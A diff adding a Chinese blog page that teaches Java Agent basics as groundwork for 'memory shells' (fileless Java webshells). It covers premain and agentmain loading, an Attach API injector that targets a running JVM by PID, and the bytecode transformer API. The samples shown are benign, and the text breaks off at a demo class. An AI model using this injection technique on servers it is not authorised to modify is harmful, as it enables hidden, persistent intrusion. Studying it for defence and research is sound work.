@@ -1,0 +1,603 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Agent内存马基础 · 月笔记</title>
+<meta name="description" content="Java Agent入门 简介 在学习之前我们需要了解一下Java Agent是什么东西。 在jdk1.5之后引入了 java.lang.instrument 包，该包提供了检测Java程序的api。比如用于监控、收集性能信息、诊断问题，通过java.lang.instrument 实现的工具我们称之为Java Agent。 Java A…">
+<meta property="og:title" content="Agent内存马基础 · 月笔记">
+<meta property="og:description" content="Java Agent入门 简介 在学习之前我们需要了解一下Java Agent是什么东西。 在jdk1.5之后引入了 java.lang.instrument 包，该包提供了检测Java程序的api。比如用于监控、收集性能信息、诊断问题，通过java.lang.instrument 实现的工具我们称之为Java Agent。 Java A…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/eu0siv788foo67ir.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/eu0siv788foo67ir.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=运行时安全">运行时安全</a>
+      <span>/</span><span class="crumb-current">运行时安全 / 内存马 / agent内存马</span>
+    </nav>
+    <h1>Agent内存马基础</h1>
+    <div class="article-meta">
+      <span>2026-06-09</span><span class="dot">·</span>
+      <span>2.1 万字</span><span class="dot">·</span>
+      <span>约 47 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/eu0siv788foo67ir" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<h1 id="java-agent入门">Java Agent入门<a class="anchor" href="#java-agent入门" aria-hidden="true">#</a></h1>
+<h2 id="简介">简介<a class="anchor" href="#简介" aria-hidden="true">#</a></h2>
+<p>在学习之前我们需要了解一下Java Agent是什么东西。</p>
+<p>在jdk1.5之后引入了&lt;font style="color:rgb(82, 95, 127);"&gt;java.lang.instrument 包，该包提供了检测Java程序的api。比如用于监控、收集性能信息、诊断问题，通过java.lang.instrument 实现的工具我们称之为Java Agent。&lt;/font&gt;</p>
+<font style="color:rgb(82, 95, 127);">Java Agent技术能够在不影响正常编译的情况下，在字节码层面对类和方法进行修改。</font>
+<font style="color:rgb(82, 95, 127);">我们可以把Java Agent理解成一种代码注入的方式，Agent内存马就是利用了这一特性使其动态修改类的特定方法，将我们的恶意代码加进去。</font>
+<font style="color:rgb(82, 95, 127);">Java Agent支持两种方式进行加载：</font>
+<ul><li>&lt;font style="color:rgb(82, 95, 127);"&gt;实现premain方法，在JVM启动前加载&lt;/font&gt;</li><li>&lt;font style="color:rgb(82, 95, 127);"&gt;实现agentmain方法，在JVM启动后加载&lt;/font&gt;</li></ul>
+<h2 id="ltfont-stylecolorrgb82-95-127gt实现premian方法ltfontgt">&lt;font style="color:rgb(82, 95, 127);"&gt;实现premian方法&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb82-95-127gt实现premian方法ltfontgt" aria-hidden="true">#</a></h2>
+<p>premian函数声明如下，有<strong>Instrumentation inst</strong>参数的优先级更高</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">    public static void premain(String agentArgs, Instrumentation inst);
+    public static void premain(String agentArgs);</code></pre></figure>
+<p>接下来我们编写一个简单的Demo进行测试</p>
+<p>首先创建一个maven项目，并创建一个实现premian方法的Demo类</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.premian;
+
+import java.lang.instrument.Instrumentation;
+
+public class PremainDemo {
+    public static void premain(String agentArgs, Instrumentation inst) throws Exception {
+        for (int i = 0; i &lt; 10; i++) {
+            System.out.println(&quot;hello I`m premain agent!!!&quot;);
+        }
+    }
+}</code></pre></figure>
+<font style="color:rgb(102, 102, 102);">在</font>`<font style="color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);">src/main/resources/</font>`<font style="color:rgb(102, 102, 102);">目录下创建</font>`<font style="color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);">META-INF/MANIFEST.MF</font>`<font style="color:rgb(102, 102, 102);">，需要指定</font>`<font style="color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);">Premain-Class</font>`<font style="color:rgb(102, 102, 102);">，确保最后一定要有空行</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">Manifest-Version: 1.0
+Premain-Class: moon5.fun.premian.PremainDemo</code></pre></figure>
+<p>之后利用javac编译成class文件，再用jar命令打包成agent.jar（注意要在java目录中进行编译和打包）</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">jar cvfm agent.jar ..\resources\META-INF\MANIFEST.MF .\moon5\fun\premian\PremainDemo.class</code></pre></figure>
+<p>再创建一个普通类作为测试demo</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.premian;
+
+public class Hello {
+    public static void main(String[] args) {
+        System.out.println(&quot;hello world&quot;);
+    }
+}</code></pre></figure>
+<p>创建Hello.mf(可以在本目录下，也可以在resources目录中)</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">Manifest-Version: 1.0
+Main-Class: moon5.fun.premian.Hello</code></pre></figure>
+<p>利用同样的方法打包成hello.jar</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779454038754-4d02ab67-73a2-4dd6-8500-6fe013affd0b.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>接下来通过-javaagent:agent.jar参数在JVM启动前优先加载agent</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">java -javaagent:agent.jar -jar .\hello.jar</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779454070570-8472cb90-29c9-482d-9d27-80e18e8c8da2.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>可以看到agent中premain的代码被优先执行了</p>
+<h2 id="实现agentmain方法">实现agentmain方法<a class="anchor" href="#实现agentmain方法" aria-hidden="true">#</a></h2>
+<p>premain方法是在JVM启动前加载的，但大多数情况JVM都是已经运行了的，&lt;font style="color:rgb(82, 95, 127);"&gt;在 jdk 1.6 中实现了attach-on-demand（按需附着），我们可以使用 Attach API 动态加载 agent ，然而 Attach API 在 tool.jar 中，jvm 启动时是默认不加载该依赖的，需要我们在 classpath 中额外进行指定&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779455669588-77cf9cb7-9b86-46c2-b551-a19809ca1b26.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779454617407-22b4b1dd-2b82-49ef-815e-9fdb6bcee409.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>我们使用agentmain方法来进行代理操作</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public static void agentmain (String agentArgs, Instrumentation inst)
+public static void agentmain (String agentArgs)</code></pre></figure>
+<p>先编写实现agentmain方法的Demo类，和之前一样</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.agentmain;
+
+import java.lang.instrument.Instrumentation;
+
+public class AgentmainDemo {
+    public static void agentmain(String agentArgs, Instrumentation inst) throws Exception {
+        for (int i = 0; i &lt; 10; i++) {
+            System.out.println(&quot;hello I`m premain agent!!!&quot;);
+        }
+    }
+}</code></pre></figure>
+<p>创建<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;Agent.mf&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;，加入&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;Agent-Class&lt;/font&gt;</code></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">Manifest-Version: 1.0
+Main-Class: moon5.fun.agentmain.AgentMain
+Agent-Class: moon5.fun.agentmain.AgentmainDemo</code></pre></figure>
+<p>和之前不同的是，这种方法不是通过java命令的参数来指定的，&lt;font style="color:rgb(102, 102, 102);"&gt;官方为了实现启动后加载，提供了&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;Attach API&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;。Attach API 很简单，只有 2 个主要的类，都在 &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;com.sun.tools.attach&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt; 包里面。着重关注的是&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;VitualMachine&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;这个类。&lt;/font&gt;</p>
+<h3 id="ltfont-stylecolorrgb102-102-102gtvitualmachineltfontgt">&lt;font style="color:rgb(102, 102, 102);"&gt;VitualMachine&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb102-102-102gtvitualmachineltfontgt" aria-hidden="true">#</a></h3>
+<font style="color:rgb(82, 95, 127);">VirtualMachine 可以来实现获取系统信息，内存dump、现成dump、类信息统计（例如JVM加载的类）。里面配备有几个方法LoadAgent，Attach 和 Detach 。下面来看看这几个方法的作用</font>
+<p><strong>&lt;font style="color:rgb(82, 95, 127);"&gt;Attach&lt;/font&gt;</strong>&lt;font style="color:rgb(82, 95, 127);"&gt; &lt;/font&gt;&lt;font style="color:rgb(82, 95, 127);"&gt;：该类允许我们通过给attach方法传入一个jvm的pid(进程id)，远程连接到jvm上&lt;/font&gt;</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">VirtualMachine vm = VirtualMachine.attach(v.id());</code></pre></figure>
+<p><strong>&lt;font style="color:rgb(82, 95, 127);"&gt;loadAgent&lt;/font&gt;</strong>&lt;font style="color:rgb(82, 95, 127);"&gt;：向jvm注册一个代理程序agent，在该agent的代理程序中会得到一个Instrumentation实例，该实例可以 在class加载前改变class的字节码，也可以在class加载后重新加载。在调用Instrumentation实例的方法时，这些方法会使用ClassFileTransformer接口中提供的方法进行处理。&lt;/font&gt;</p>
+<p><strong>&lt;font style="color:rgb(82, 95, 127);"&gt;Detach&lt;/font&gt;</strong>&lt;font style="color:rgb(82, 95, 127);"&gt;：从 JVM 上面解除一个代理(agent)&lt;/font&gt;</p>
+<p><strong>&lt;font style="color:rgb(82, 95, 127);"&gt;看一个官方的例子就能大概理解了&lt;/font&gt;</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">// com.sun.tools.attach.VirtualMachine
+
+// 下面的示例演示如何使用VirtualMachine:
+
+        // attach to target VM
+        VirtualMachine vm = VirtualMachine.attach(&quot;2177&quot;);  
+        // start management agent
+        Properties props = new Properties();
+        props.put(&quot;com.sun.management.jmxremote.port&quot;, &quot;5000&quot;);
+        vm.startManagementAgent(props);
+        // detach
+        vm.detach();
+
+// 在此示例中，我们附加到由进程标识符2177标识的Java虚拟机。然后，使用提供的参数在目标进程中启动JMX管理代理。最后，客户端从目标VM分离。</code></pre></figure>
+<h3 id="attacher">attacher<a class="anchor" href="#attacher" aria-hidden="true">#</a></h3>
+<p>根据提供的api，我们可以编写一个attacher</p>
+<font style="color:rgb(82, 95, 127);">通过 VirtualMachine 类的 attach(pid) 方法，可以 attach 到一个运行中的 java 进程上，之后便可以通过 loadAgent(agentJarPath) 来将agent 的 jar 包注入到对应的进程，然后对应的进程会调用agentmain方法。</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.agentmain;
+
+import com.sun.tools.attach.VirtualMachine;
+
+public class AgentMain {
+    public static void main(String[] args) throws Exception {
+        String id = args[0];
+        String jarName = args[1];
+
+        System.out.println(&quot;id ==&gt; &quot; + id);
+        System.out.println(&quot;jarName ==&gt; &quot; + jarName);
+
+        VirtualMachine virtualMachine = VirtualMachine.attach(id);
+        virtualMachine.loadAgent(jarName);
+        virtualMachine.detach();
+
+        System.out.println(&quot;ends&quot;);
+    }
+}</code></pre></figure>
+<p>接下来我们进行测试，准备好agent.jar和agentMain.jar</p>
+<p>注意JVM在启动时默认不会加载tools.jar，我们可以手动指定classPath来解决</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">javac -cp &quot;.;D:\develop\java\jdk866\lib\tools.jar&quot; moon5\fun\agentmain\AgentMain.java</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779456481657-fa947843-3026-497e-bda6-8fbb341fe555.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>运行一个测试类，让程序睡一会，确保目标JVM保持在运行</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.premian;
+
+public class Hello {
+    public static void main(String[] args) throws InterruptedException {
+        System.out.println(&quot;hello world&quot;);
+        Thread.sleep(600000);
+    }
+}</code></pre></figure>
+<p>通过JPS获取目标PID</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779457241714-6d2bef99-65bb-427d-bcf0-67b73e70c01f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>执行attach，依旧要指定tools.jar的位置</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">java -cp &quot;.;agentMain.jar;D:\develop\java\jdk866\lib\tools.jar&quot; moon5.fun.agentmain.AgentMain  54728 F:\JavaLearing\agent\src\main\java\agent.jar</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779457471791-8b8bb6d6-7d78-4f2f-bb22-28954a9b64f9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779457483141-35b8c788-1b5d-4341-95b8-eabdf39021ca.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>成功attach并加载了agent</p>
+<h2 id="动态修改字节码">动态修改字节码<a class="anchor" href="#动态修改字节码" aria-hidden="true">#</a></h2>
+<p>我们在实现premain和agentmain的时候，不仅能获取到agentArgs参数，还可以获取到Instrumentation实例，那么这个Instrumentation实例是什么呢？</p>
+<p><code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;Instrumentation&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;是&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;JVMTIAgent&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;（JVM Tool Interface Agent）的一部分。Java agent通过这个类和目标JVM进行交互，从而达到修改数据的效果。&lt;/font&gt;</p>
+<font style="color:rgb(82, 95, 127);">在 Instrumentation 中增加了名叫 transformer 的 Class 文件转换器，转换器可以改变二进制流的数据</font>
+<font style="color:rgb(82, 95, 127);">Transformer 可以对未加载的类进行拦截，同时可对已加载的类进行重新拦截，所以根据这个特性我们能够实现动态修改字节码</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public interface Instrumentation {
+
+    // 增加一个 Class 文件的转换器，转换器用于改变 Class 二进制流的数据，参数 canRetransform 设置是否允许重新转换。在类加载之前，重新定义 Class 文件，ClassDefinition 表示对一个类新的定义，如果在类加载之后，需要使用 retransformClasses 方法重新定义。addTransformer方法配置之后，后续的类加载都会被Transformer拦截。对于已经加载过的类，可以执行retransformClasses来重新触发这个Transformer的拦截。类加载的字节码被修改后，除非再次被retransform，否则不会恢复。
+    void addTransformer(ClassFileTransformer transformer);
+
+    // 删除一个类转换器
+    boolean removeTransformer(ClassFileTransformer transformer);
+
+    // 在类加载之后，重新定义 Class。这个很重要，该方法是1.6 之后加入的，事实上，该方法是 update 了一个类。
+    void retransformClasses(Class&lt;?&gt;... classes) throws UnmodifiableClassException;
+
+    // 判断目标类是否能够修改。
+    boolean isModifiableClass(Class&lt;?&gt; theClass);
+
+    // 获取目标已经加载的类。
+    @SuppressWarnings(&quot;rawtypes&quot;)
+    Class[] getAllLoadedClasses();
+
+    ......
+}</code></pre></figure>
+<p>下面我们来介绍一下这其中的几个方法</p>
+<h3 id="addtransformer">addTransformer<a class="anchor" href="#addtransformer" aria-hidden="true">#</a></h3>
+<font style="color:rgb(82, 95, 127);">addTransformer 方法来用于注册 Transformer，所以我们可以通过编写 ClassFileTransformer 接口的实现类来注册我们自己的转换器</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">void addTransformer(ClassFileTransformer transformer)</code></pre></figure>
+<font style="color:rgb(82, 95, 127);">这样当类加载的时候，会进入我们自己的 Transformer 中的 transform 函数进行拦截</font>
+<font style="color:rgb(82, 95, 127);"></font>
+<h3 id="ltfont-stylecolorrgb82-95-127gtclassfiletransformerltfontgt">&lt;font style="color:rgb(82, 95, 127);"&gt;ClassFileTransformer&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb82-95-127gtclassfiletransformerltfontgt" aria-hidden="true">#</a></h3>
+<font style="color:rgb(102, 102, 102);">这是一个接口，它提供了一个</font>`<font style="color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);">transform</font>`<font style="color:rgb(102, 102, 102);">方法：</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public interface ClassFileTransformer {
+    default byte[]
+    transform(  ClassLoader         loader,
+                String              className,
+                Class&lt;?&gt;            classBeingRedefined,
+                ProtectionDomain    protectionDomain,
+                byte[]              classfileBuffer) {
+        ....
+    }
+}</code></pre></figure>
+<font style="color:rgb(102, 102, 102);">这个接口的功能在注释中写道（经过翻译）：</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">// 代理使用addTransformer方法注册此接口的实现，以便在加载，重新定义或重新转换类时调用转换器的transform方法。该实现应覆盖此处定义的转换方法之一。在Java虚拟机定义类之前，将调用变压器。
+// 有两种转换器，由Instrumentation.addTransformer（ClassFileTransformer，boolean）的canRetransform参数确定：
+// 与canRetransform一起添加的具有重转换能力的转换器为true
+// 与canRetransform一起添加为false或在Instrumentation.addTransformer（ClassFileTransformer）处添加的无法重新转换的转换器
+// 在addTransformer中注册了转换器后，将为每个新的类定义和每个类重新定义调用该转换器。具有重转换功能的转换器也将在每个类的重转换上被调用。使用ClassLoader.defineClass或其本机等效项来请求新的类定义。使用Instrumentation.redefineClasses或其本机等效项进行类重新定义的请求。使用Instrumentation.retransformClasses或其本机等效项进行类重新转换的请求。在验证或应用类文件字节之前，将在处理请求期间调用转换器。如果有多个转换器，则通过链接转换调用来构成转换。也就是说，一次转换所返回的字节数组成为转换的输入（通过classfileBuffer参数）。</code></pre></figure>
+<font style="color:rgb(102, 102, 102);">简单概括一下：</font>
+<ol><li>&lt;font style="color:rgb(102, 102, 102);"&gt;使用&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;Instrumentation.addTransformer()&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;来加载一个转换器。&lt;/font&gt;</li><li>&lt;font style="color:rgb(102, 102, 102);"&gt;转换器的返回结果（&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;transform()&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;方法的返回值）将成为转换后的字节码。&lt;/font&gt;</li><li>&lt;font style="color:rgb(102, 102, 102);"&gt;对于没有加载的类，会使用&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;ClassLoader.defineClass()&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;定义它；对于已经加载的类，会使用&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;ClassLoader.redefineClasses()&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;重新定义，并配合&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(102, 102, 102);background-color:rgba(27, 31, 35, 0.05);&quot;&gt;Instrumentation.retransformClasses&lt;/font&gt;</code>&lt;font style="color:rgb(102, 102, 102);"&gt;进行转换。&lt;/font&gt;</li></ol>
+<h3 id="getallloadedclassesismodfiableclasses">getAllLoadedClasses/isModfiableClasses<a class="anchor" href="#getallloadedclassesismodfiableclasses" aria-hidden="true">#</a></h3>
+<font style="color:rgb(82, 95, 127);">getAllLoadedClasses 方法能列出所有已加载的 Class，我们可以通过遍历 Class 数组来寻找我们需要重定义的 class</font>
+<font style="color:rgb(82, 95, 127);">isModifableClasses可以判断某个类是否能被加载</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.agentmain;
+
+import java.lang.instrument.Instrumentation;
+
+public class AgentmainDemo {
+    public static void agentmain(String agentArgs, Instrumentation inst) throws Exception {
+        Class[] classes = inst.getAllLoadedClasses();
+        for (Class aClass : classes) {
+            System.out.println(&quot;class ==&gt; &quot; + aClass.getName() + &quot;\n\t&quot; + &quot;Modifiable ==&gt; &quot; + (inst.isModifiableClass(aClass) ? &quot;true&quot; : &quot;false&quot;) + &quot;\n&quot;);
+        }
+    }
+}</code></pre></figure>
+<p>重新attach到某个JVM</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">hello world
+class ==&gt; moon5.fun.agentmain.AgentmainDemo
+	Modifiable ==&gt; true
+
+class ==&gt; moon5.fun.premian.Hello
+	Modifiable ==&gt; true
+
+class ==&gt; com.intellij.rt.execution.application.AppMainV2$1
+	Modifiable ==&gt; true
+
+class ==&gt; com.intellij.rt.execution.application.AppMainV2
+	Modifiable ==&gt; true
+........</code></pre></figure>
+<h3 id="retransformclasses">retransformClasses<a class="anchor" href="#retransformclasses" aria-hidden="true">#</a></h3>
+<font style="color:rgb(82, 95, 127);">retransformClasses 方法能对已加载的 class 进行重新定义，也就是说如果我们的目标类已经被加载的话，我们可以调用该函数，来重新触发这个Transformer的拦截，以此达到对已加载的类进行字节码修改的效果</font>
+<font style="color:rgb(82, 95, 127);"></font>
+<h3 id="ltfont-stylecolorrgb82-95-127gtdemoltfontgt">&lt;font style="color:rgb(82, 95, 127);"&gt;Demo&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb82-95-127gtdemoltfontgt" aria-hidden="true">#</a></h3>
+<font style="color:rgb(82, 95, 127);">首先利用 addTransformer 注册一个 transformer ，然后创建一个 ClassFileTransformer 抽象类的实现类，然后 override transform 方法</font>
+<p><strong>&lt;font style="color:rgb(82, 95, 127);"&gt;DemoTest&lt;/font&gt;</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.instrumentation;
+
+import java.lang.instrument.Instrumentation;
+
+public class DemoTest {
+    public static void agentmain(String agentArgs, Instrumentation inst) {
+        try {
